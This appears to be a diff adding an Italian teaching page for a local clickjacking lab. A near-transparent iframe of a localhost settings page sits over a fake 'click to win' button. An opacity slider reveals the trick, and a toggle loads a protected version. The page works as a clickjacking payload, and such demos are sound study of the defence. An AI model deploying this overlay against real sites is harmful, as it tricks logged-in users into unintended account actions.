@@ -1,0 +1,32 @@
+<!doctype html>
+<html lang="it"><head><meta charset="utf-8"><title>Gioco: clicca il pulsante!</title>
+<style>
+  body { font-family: system-ui, sans-serif; max-width: 46rem; margin: 2rem auto; padding: 0 1rem; background: #fff4f4; }
+  .scena { position: relative; width: 420px; height: 120px; margin: 1rem 0; }
+  .esca { position: absolute; top: 0; left: 16px; width: 16rem; font-size: 1.2rem; padding: 1rem 1.5rem;
+          background: #e91e63; color: #fff; border: 0; border-radius: 8px; }
+</style></head>
+<body>
+<h1>Clicca il pulsante e vinci!</h1>
+<p>Sito dell'attaccante. Prima fai il login su <code>localhost:8000</code> come alice.</p>
+
+<!-- >>> trappola -->
+<div class="scena">
+  <!-- Sotto: il pulsante finto che la vittima crede di cliccare -->
+  <button class="esca">CLICCA QUI PER VINCERE</button>
+  <!-- Sopra: il sito vero in un iframe trasparente, fatto scorrere fino al form con #bottone -->
+  <iframe id="vittima" src="http://localhost:8000/impostazioni.php#bottone"
+          style="position:absolute; top:0; left:0; width:420px; height:120px; border:0; opacity:0.0001"></iframe>
+</div>
+<!-- <<< trappola -->
+
+<p><label>Opacità dell'iframe (per vedere il trucco):
+  <input type="range" min="0" max="100" value="0" oninput="document.getElementById('vittima').style.opacity = Math.max(this.value / 100, 0.0001)"></label></p>
+<p><label><input type="checkbox" onchange="document.getElementById('vittima').src =
+  'http://localhost:8000/impostazioni.php' + (this.checked ? '?safe=1' : '') + '#bottone'">
+  Usa la versione protetta (<code>impostazioni.php?safe=1</code>)</label></p>
+<p>Dopo il click, guarda il profilo su <a href="http://localhost:8000/impostazioni.php">localhost:8000/impostazioni.php</a>.</p>
+<p style="color:#666;font-size:.9rem">Apri questa pagina come <code>localhost:9000</code>: è un'origine diversa da
+<code>localhost:8000</code> (cambia la porta) ma lo stesso &laquo;sito&raquo;, quindi il browser invia il cookie anche
+dentro l'iframe. Un attacco reale da un altro dominio funziona allo stesso modo se il cookie ha <code>SameSite=None</code>.</p>
+</body></html>
